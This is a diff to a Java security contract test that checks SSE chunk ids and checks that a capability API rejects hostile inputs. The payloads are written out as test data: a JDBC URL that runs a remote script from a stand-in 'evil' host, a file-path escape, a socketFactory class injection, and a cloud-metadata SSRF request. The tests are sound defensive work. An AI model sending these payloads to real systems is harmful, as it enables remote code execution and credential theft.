@@ -135,6 +135,17 @@ class ReliabilityAndSecurityContractTest {
                                 if (!body.contains("[DONE]")) {
                                     return "SSE missing [DONE] on idx=" + idx + ": " + body;
                                 }
+                                for (String line : body.split("\\r?\\n")) {
+                                    String trimmed = line.strip();
+                                    if (!trimmed.startsWith("data:")) continue;
+                                    String payload = trimmed.substring(5).strip();
+                                    if (payload.isEmpty() || "[DONE]".equals(payload)) continue;
+                                    JsonNode chunk = json.readTree(payload);
+                                    String id = chunk.path("id").asText("");
+                                    if (!id.startsWith("chatcmpl-") || id.length() <= "chatcmpl-".length()) {
+                                        return "SSE chunk missing run id on idx=" + idx + ": " + payload;
+                                    }
+                                }
                             } else if (!body.contains("压力测试响应完成。")) {
                                 return "Unexpected body on idx=" + idx + ": " + body;
                             }
@@ -223,6 +234,27 @@ class ReliabilityAndSecurityContractTest {
                         "jdbc", Map.of("sql", badSql)), Map.of());
                 assertEquals(400, resp.statusCode(), () -> "Expected 400 for SQL: " + badSql + ", got: " + resp.body());
             }
+
+            // 2b. 恶意 JDBC URL 与云元数据 HTTP 地址拦截
+            for (String badUrl : List.of(
+                    "jdbc:h2:mem:x;INIT=RUNSCRIPT FROM 'http://evil/p.sql'",
+                    "jdbc:h2:file:/tmp/escape",
+                    "jdbc:postgresql://127.0.0.1:5432/db?socketFactory=org.example.Evil")) {
+                var resp = send(admin, api, "POST", "capabilities", Map.of(
+                        "id", "bad_url_" + UUID.randomUUID().toString().substring(0, 6),
+                        "description", "JDBC URL 拦截测试",
+                        "kind", "JDBC",
+                        "source", "external",
+                        "operation", "datasource",
+                        "jdbc", Map.of("url", badUrl, "username", "reader")), Map.of());
+                assertEquals(400, resp.statusCode(), () -> "Expected 400 for JDBC URL: " + badUrl + ", got: " + resp.body());
+            }
+            var metaResp = send(admin, api, "POST", "capabilities/check", Map.of(
+                    "kind", "HTTP",
+                    "source", "external",
+                    "operation", "/latest/meta-data",
+                    "http", Map.of("method", "GET", "baseUrl", "http://169.254.169.254", "auth", "none")), Map.of());
+            assertEquals(400, metaResp.statusCode(), metaResp::body);
 
             // 3. 技能 queries/ 写操作 SQL 拦截
             String skillMd = "---\nname: sql-guard-test\ndescription: 拦截测试\n---\n步骤";
